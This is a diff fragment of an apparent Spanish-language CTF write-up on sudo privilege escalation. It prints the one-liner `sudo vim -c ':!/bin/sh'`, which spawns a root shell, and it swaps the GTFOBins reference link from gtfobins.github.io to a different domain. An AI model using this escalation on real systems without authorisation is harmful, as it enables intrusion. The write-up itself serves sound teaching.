@@ -146,7 +146,7 @@ La salida de `sudo -l` nos indica que el usuario `mario` puede ejecutar **`vim`*
 
 ### Explotación con GTFOBins (`vim`)
 
-Consultando [GTFOBins](https://gtfobins.github.io/gtfobins/vim/#sudo), podemos aprovechar el permiso sobre `vim` para lanzar una shell interactiva con privilegios de superusuario ejecutando:
+Consultando [GTFOBins](https://gtfobins.gm7.org/gtfobins/vim/#sudo), podemos aprovechar el permiso sobre `vim` para lanzar una shell interactiva con privilegios de superusuario ejecutando:
 
 ```bash
 sudo vim -c ':!/bin/sh'
